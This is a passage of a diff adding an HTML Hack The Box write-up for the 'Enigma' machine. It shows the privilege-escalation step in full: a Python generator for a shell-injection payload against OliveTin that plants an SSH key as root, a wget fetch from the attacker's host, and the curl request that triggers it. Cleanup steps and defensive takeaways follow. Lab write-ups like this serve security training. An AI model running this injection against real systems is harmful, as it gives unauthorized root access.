+      <div class="ln"><span class="pc">$</span><code>su haris   # password: bestfriends</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>cat ~/user.txt</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code><span class="redact">🔒 ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓</span>   ← USER FLAG ✅</code></div>
+      <div class="ln cmt"><code># stability: append YOUR public key to /home/haris/.ssh/authorized_keys (on TARGET), then ssh in</code></div>
+    </div>
+  </div>
+  <div class="flagbox"><div class="fl">🚩 USER FLAG · haris</div><span class="redact">🔒 HTB{▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓}</span><div class="stamp">REDACTED</div></div>
+  <div class="notice">⚠ REDACTION NOTICE — flags render as redacted blocks; raw hashes are never published in public artifacts.</div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span><b>$2y$10$</b> is bcrypt — crackable on CPU with john when hashcat has no OpenCL backend. One cracked hash converts a web shell into a real user with a home directory and an SSH path.</div>
+</section>
+
+<section id="s05" class="c-gd reveal">
+  <div class="phase"><span class="hex">0x05</span><h2>OLIVETIN ROOT</h2><span class="pill">shell template · single-quote breakout</span><small>A ROOT SERVICE THAT EVALS ITS OWN CONFIG</small></div>
+  <p><strong>OliveTin</strong> listens on <strong>127.0.0.1:1337</strong>, runs as root, and allows guest execution. Its <code>backup_database</code> action interpolates <code>db_pass</code> between single quotes inside a shell string — break the quote, own the box.</p>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> haris@enigma:~</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>ss -tulpn | grep 1337</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>127.0.0.1:1337  users:(("OliveTin",...))   ← root-owned, loopback-only</code></div>
+      <div class="ln"><span class="pc">$</span><code>cat /etc/OliveTin/config.yaml</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>shell: "mysqldump -u &lt;db_user&gt; -p'&lt;db_pass&gt;' &lt;db_name&gt; &gt; /opt/backups/backup.sql"</code></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma — gen_olivetin_json.py</span>
+      <span class="tools"><button class="cpy" data-copyall="#olipysrc" data-label="COPY ALL">COPY ALL</button><button class="cpy" data-dlpy="#olipysrc" data-file="gen_olivetin_json.py" data-label="⬇ .PY">⬇ .PY</button></span>
+    </div>
+<pre class="src" id="olipysrc">#!/usr/bin/env python3
+"""Enigma - build the OliveTin backup_database injection JSON.
+Base64 the payload: nested bash/JSON quoting is unwinnable by hand."""
+import base64, json
+
+PUBKEY = ("ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHoD3bFxg79mpPiDB7iB0+"
+          "AfjZzaGPuZcOUfnI5pqHsx smey@kali")
+
+cmd = (f"mkdir -p /root/.ssh &amp;&amp; echo '{PUBKEY}' &gt;&gt; /root/.ssh/authorized_keys "
+       f"&amp;&amp; chmod 700 /root/.ssh &amp;&amp; chmod 600 /root/.ssh/authorized_keys")
+b64 = base64.b64encode(cmd.encode()).decode()
+
+payload = {
+    "actionId": "backup_database",
+    "arguments": [
+        {"name": "db_user", "value": "backup_svc"},
+        {"name": "db_pass", "value": f"x' ; echo {b64} | base64 -d | bash ; #"},
+        {"name": "db_name", "value": "production"},
+    ],
+}
+with open("/tmp/pwn2.json", "w") as f:
+    json.dump(payload, f, indent=2)
+print("[+] /tmp/pwn2.json written — fire with StartActionAndWait")</pre>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> haris@enigma:~</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>wget http://10.10.15.147:8000/gen_olivetin_json.py &amp;&amp; python3 gen_olivetin_json.py</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>curl -s -X POST http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartActionAndWait -H 'Content-Type: application/json' -d @/tmp/pwn2.json</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>mysqldump error (expected) — injected commands already ran as root</code></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>ssh root@10.129.239.191</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>cat /root/root.txt</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code><span class="redact">🔒 ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓</span>   ← ROOT FLAG ✅</code></div>
+    </div>
+  </div>
+  <div class="flagbox root"><div class="fl">👑 ROOT FLAG · enigma · uid=0</div><span class="redact">🔒 HTB{▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓}</span><div class="stamp">REDACTED</div></div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>The template wraps <b>db_pass</b> in single quotes; <code>x' ; … ; #</code> closes the quote, runs our base64 pipeline, and comments out the remainder. OliveTin runs the action <b>as root</b> with <b>guest execution enabled</b> — the loopback bind is the only "protection", and we're already local. Writing an SSH key beats exfiltrating output through the action API.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA</span>The mysqldump failure in the response is <strong>expected noise</strong> (db name commented out). <b>StartActionAndWait</b> returns action status, not stdout — verify success by SSH'ing, not by reading the JSON.</div>
+</section>
+
+<section id="sE7" class="c-or reveal">
+  <div class="phase"><span class="hex">0xE7</span><h2>DEBUG LOG</h2><small>EVERY ERROR, DECODED</small></div>
+  <div class="ecard"><span class="eid">E1</span><code class="estr">hashcat: No OpenCL devices found / kernel build failed</code><p class="efix">FIX: Kali VMs lack GPU passthrough. Install pocl-opencl-icd for CPU OpenCL, or just use john — bcrypt cracks fine on CPU with rockyou.</p></div>
+  <div class="ecard"><span class="eid">E2</span><code class="estr">exploit.py uploaded to wrong module — 404 / no execution</code><p class="efix">FIX: PoC hardcodes module/plugin IDs. Run --check -v first to discover the real upload endpoint (here Module 15/19) before firing the shell.</p></div>
+  <div class="ecard"><span class="eid">E3</span><code class="estr">sh: syntax error: unterminated quoted string (nested quotes via JSON)</code><p class="efix">FIX: quoting hell. Base64-encode the payload and pipe to bash — x' ; echo &lt;b64&gt; | base64 -d | bash ; # — zero nested quotes survive to break it.</p></div>
+  <div class="ecard"><span class="eid">E4</span><code class="estr">ssh root@10.129.239.191: Permission denied (publickey)</code><p class="efix">FIX: the public key was appended to Kali's own authorized_keys. It belongs on the TARGET (/root/.ssh/authorized_keys) — check the prompt before pasting.</p></div>
+  <div class="ecard"><span class="eid">E5</span><code class="estr">mount: wrong fs type / bad option on 10.129.239.191:/srv/nfs/onboarding</code><p class="efix">FIX: export needs legacy negotiation — mount -t nfs -o vers=3,nolock. Default NFSv4 negotiation fails against this rpcbind setup.</p></div>
+</section>
+
+<section id="s0P" class="c-cy reveal">
+  <div class="phase"><span class="hex" style="background:var(--cyan);box-shadow:0 0 10px rgba(0,229,255,.5)">0x0P</span><h2>OPSEC / CLEANUP</h2><small>CLOSE EVERY DOOR YOU OPENED</small></div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> root@enigma:~</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>sed -i '/smey@kali/d' /root/.ssh/authorized_keys /home/haris/.ssh/authorized_keys</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>rm -f /tmp/pwn2.json /tmp/gen_olivetin_json.py</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>sudo umount /mnt/enigma &amp;&amp; rm -f hashes.txt</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <ul class="scope">
+    <li>All techniques executed against an <strong>authorized Hack The Box lab instance</strong> (10.129.239.191) only — never production NFS exports or support portals.</li>
+    <li>Remove planted SSH keys first: a leftover root authorized_keys entry is a permanent backdoor for whoever scans next.</li>
+    <li>Never reuse stale writeup IPs; yours are <strong>10.129.239.191 / 10.10.15.147</strong>.</li>
+    <li>Cracked hashes and recovered creds stay in your vault; flags stay redacted in public artifacts.</li>
+  </ul>
+</section>
+
+<section id="sFF" class="c-pu reveal">
+  <div class="phase"><span class="hex">0xFF</span><h2>INTEL / TAKEAWAYS</h2><small>THE PLAYBOOK</small></div>
+  <ol class="tk">
+    <li><b>Never export sensitive directories over NFS with <code>*</code>.</b> Use strict IP allowlists — the onboarding PDF was the entire initial-access chain.</li>
+    <li><b>Enforce unique passwords per service.</b> One "temporary corporate password" reused across webmail and internal apps was the critical pivot.</li>
+    <li><b>Never pass user-controlled filenames into shell commands.</b> Use language-native libraries (<code>subprocess</code> with <code>shell=False</code>) or strict allowlists — P7M names became www-data.</li>
+    <li><b>Privileged automation must sanitize all inputs.</b> OliveTin interpolated DB credentials into a shell string and ran it as root with guest execution on.</li>
+    <li><b>Base64 beats quoting hell.</b> When injection crosses JSON + bash + single quotes, encode the payload and pipe to bash.</li>
+    <li><b>Verify PoCs before firing.</b> <code>--check -v</code> catches hardcoded module IDs; expected errors (mysqldump failing) are not failures.</li>
+    <li><b>Know your cracking fallbacks.</b> No OpenCL? john on CPU still cracks bcrypt from rockyou. The prompt and the platform decide the tool.</li>
+  </ol>
+</section>
+
+</main>
+</div>
+
+<footer>
+<pre>  ██████╗  ██████╗ 
+ ██╔════╝ ██╔════╝ 
+ ██║  ███╗██║  ███╗
+ ██║   ██║██║   ██║
+ ╚██████╔╝╚██████╔╝
+  ╚═════╝  ╚═════╝ </pre>
+  <p>ENIGMA → ROOT // S11W6 CLEARED // AUTHORIZED LAB INSTANCE ONLY</p>
+  <p>WRITEUP BY <b>C1PH3R5T0RM</b> · AFFILIATED WITH <span class="cy">SudoC4T</span></p>
+  <p>STAY STEALTHY. STAY CURIOUS. 🏴</p>
+</footer>
+</div>
+
+<div id="fx" class="closed" role="region" aria-label="FX calibration console">
+  <header id="fxhead">⚙ FX CALIBRATION <span>▸</span></header>
+  <div class="body">
+    <label>RAIN SPEED <input type="range" id="fxSpeed" min="20" max="120" step="5"></label>
+    <label>RAIN DENSITY <input type="range" id="fxDens" min="10" max="24" step="2"></label>
+    <label>SCANLINES <input type="checkbox" id="fxScan"></label>
+    <label>FLICKER <input type="checkbox" id="fxFlick"></label>
+    <label>GLOW <input type="checkbox" id="fxGlow"></label>
+  </div>
+</div>
+<button id="top" title="Back to top" aria-label="Back to top">↑</button>
+
+<script>
+(function(){
+"use strict";
+var RM = window.matchMedia && matchMedia('(prefers-reduced-motion: reduce)').matches;
+var FX;
+try{ FX = JSON.parse(localStorage.getItem('c1_fx_v1')) || {}; }catch(e){ FX = {}; }
+FX.speed = +FX.speed || 55; FX.dens = +FX.dens || 16;
+FX.scan = FX.scan !== false; FX.flick = FX.flick !== false; FX.glow = FX.glow !== false;
+function saveFX(){ try{ localStorage.setItem('c1_fx_v1', JSON.stringify(FX)); }catch(e){} }
+var cv = document.getElementById('rain'), cx = cv.getContext('2d'), timer = null, cols, drops, W, H;
+var GL = 'アカサタナハマヤラワ0123456789ABCDEF#$%&*<>';
+function sizeRain(){ W = cv.width = innerWidth; H = cv.height = innerHeight; cols = Math.floor(W/FX.dens); drops = []; for(var i=0;i<cols;i++) drops[i] = Math.random()*-40; }
+function drawRain(){
+  cx.fillStyle = 'rgba(4,6,10,.09)'; cx.fillRect(0,0,W,H);
+  cx.fillStyle = '#39ff14'; cx.font = FX.dens + 'px monospace';
+  for(var i=0;i<cols;i++){
+    var ch = GL[(Math.random()*GL.length)|0];
+    cx.fillText(ch, i*FX.dens, drops[i]*FX.dens);
+    if(drops[i]*FX.dens > H && Math.random() > .975) drops[i] = 0;
+    drops[i]++;
+  }
+}
+function startRain(){ if(timer) clearInterval(timer); if(RM){ sizeRain(); drawRain(); return; } sizeRain(); timer = setInterval(drawRain, FX.speed); }
+function applyFX(){
+  document.getElementById('crt').style.display = FX.scan ? '' : 'none';
+  document.body.classList.toggle('noflick', !FX.flick);
+  document.body.classList.toggle('noglow', !FX.glow);
+  startRain();
+}
+addEventListener('resize', function(){ sizeRain(); });
+var fx = document.getElementById('fx');
+document.getElementById('fxhead').addEventListener('click', function(){ fx.classList.toggle('closed'); });
+document.getElementById('fxbtn').addEventListener('click', function(){ fx.classList.toggle('closed'); });
+function bind(id, key, isBool){
+  var el = document.getElementById(id);
+  if(isBool){ el.checked = FX[key]; el.addEventListener('change', function(){ FX[key] = el.checked; saveFX(); applyFX(); }); }
+  else{ el.value = FX[key]; el.addEventListener('input', function(){ FX[key] = +el.value; saveFX(); applyFX(); }); }
+}
+bind('fxSpeed','speed'); bind('fxDens','dens'); bind('fxScan','scan',true); bind('fxFlick','flick',true); bind('fxGlow','glow',true);
+applyFX();
+var PH = [
+  '> nfs leak → cred reuse → cve-2025-69212 → bcrypt crack → olivetin eval → root',
+  '> the onboarding pdf is the password policy',
+  '> base64 beats quoting hell, every time',
+  '> stay stealthy. stay curious. 🏴'
+];
+var tw = document.getElementById('tw');
+if(RM){ tw.textContent = PH[0]; }
+else{
+  var pi=0, ci=0, del=false;
+  (function tick(){
+    var s = PH[pi];
+    ci += del ? -1 : 1;
+    tw.textContent = s.slice(0, ci);
+    var d = del ? 22 : 42;
+    if(!del && ci === s.length){ d = 1600; del = true; }
+    else if(del && ci === 0){ del = false; pi = (pi+1) % PH.length; d = 350; }
+    setTimeout(tick, d);
+  })();
+}
+var done = false;
+function firePwn(){
+  if(done) return; done = true;
+  var f = document.getElementById('fill'), p = document.getElementById('pct');
+  if(RM){ f.style.width = '100%'; p.textContent = '100'; return; }
+  f.style.width = '100%';
+  var n = 0, iv = setInterval(function(){ n++; p.textContent = n; if(n >= 100) clearInterval(iv); }, 24);
+}
+if('IntersectionObserver' in window){
+  new IntersectionObserver(function(en,ob){ en.forEach(function(e){ if(e.isIntersecting){ firePwn(); ob.disconnect(); } }); }, {threshold:.4})
+    .observe(document.getElementById('pwnwrap'));
+}else{ firePwn(); }
+var revs = document.querySelectorAll('.reveal');
+if(RM || !('IntersectionObserver' in window)){ Array.prototype.forEach.call(revs, function(r){ r.classList.add('in'); }); }
+else{
+  var io = new IntersectionObserver(function(en){ en.forEach(function(e){ if(e.isIntersecting){ e.target.classList.add('in'); io.unobserve(e.target); } }); }, {threshold:.12});
+  Array.prototype.forEach.call(revs, function(r){ io.observe(r); });
+}
+var secs = ['s00','s01','s02','s03','s04','s05','sE7','s0P','sFF'].map(function(id){ return document.getElementById(id); });
+var links = document.querySelectorAll('a[data-spy]');
+var topBtn = document.getElementById('top');
+function onScroll(){
+  var h = document.documentElement;
+  var max = h.scrollHeight - h.clientHeight;
+  document.getElementById('prog').style.width = (max > 0 ? (h.scrollTop / max) * 100 : 0) + '%';
+  topBtn.classList.toggle('show', h.scrollTop > 600);
+  var y = h.scrollTop + 130, cur = secs[0].id;
+  for(var i=0;i<secs.length;i++){ if(secs[i].offsetTop <= y) cur = secs[i].id; }
+  Array.prototype.forEach.call(links, function(a){ a.classList.toggle('on', a.getAttribute('data-spy') === cur); });
+}
+addEventListener('scroll', onScroll, {passive:true}); onScroll();
+topBtn.addEventListener('click', function(){ scrollTo({top:0, behavior: RM ? 'auto' : 'smooth'}); });
+function copyText(t){
+  if(navigator.clipboard && window.isSecureContext) return navigator.clipboard.writeText(t);
+  return new Promise(function(res, rej){
+    var ta = document.createElement('textarea');
+    ta.value = t; ta.style.position = 'fixed'; ta.style.opacity = '0';
+    document.body.appendChild(ta); ta.select();
+    try{ document.execCommand('copy') ? res() : rej(new Error('exec')); }
+    catch(e){ rej(e); } finally{ ta.remove(); }
+  });
+}
+function flash(btn, ok){
+  var lbl = btn.getAttribute('data-label') || 'COPY';
+  btn.textContent = ok ? 'COPIED' : 'FAILED';
+  btn.classList.toggle('ok', ok); btn.classList.toggle('err', !ok);
+  setTimeout(function(){ btn.textContent = lbl; btn.classList.remove('ok','err'); }, 1200);
+}
+Array.prototype.forEach.call(document.querySelectorAll('.ln .cpy'), function(btn){
+  btn.setAttribute('data-label','COPY');
+  btn.addEventListener('click', function(){
+    var code = btn.parentNode.querySelector('code');
+    copyText(code.textContent).then(function(){ flash(btn, true); }, function(){ flash(btn, false); });
+  });
+});
+Array.prototype.forEach.call(document.querySelectorAll('[data-copyall]'), function(btn){
+  btn.addEventListener('click', function(){
+    var src = document.querySelector(btn.getAttribute('data-copyall'));
+    copyText(src.textContent).then(function(){ flash(btn, true); }, function(){ flash(btn, false); });
+  });
+});
+function dl(text, name, type){
+  var a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob([text], {type:type}));
+  a.download = name; document.body.appendChild(a); a.click();
+  setTimeout(function(){ URL.revokeObjectURL(a.href); a.remove(); }, 400);
+}
+Array.prototype.forEach.call(document.querySelectorAll('[data-dlpy]'), function(btn){
+  btn.addEventListener('click', function(){
+    var src = document.querySelector(btn.getAttribute('data-dlpy'));
+    dl(src.textContent, btn.getAttribute('data-file'), 'text/x-python');
+  });
+});
+document.getElementById('dlhtml').addEventListener('click', function(){
+  dl('<!DOCTYPE html>\n' + document.documentElement.outerHTML, 'enigma-writeup.html', 'text/html');
+});
+})();
+</script>
+</body>
+</html>
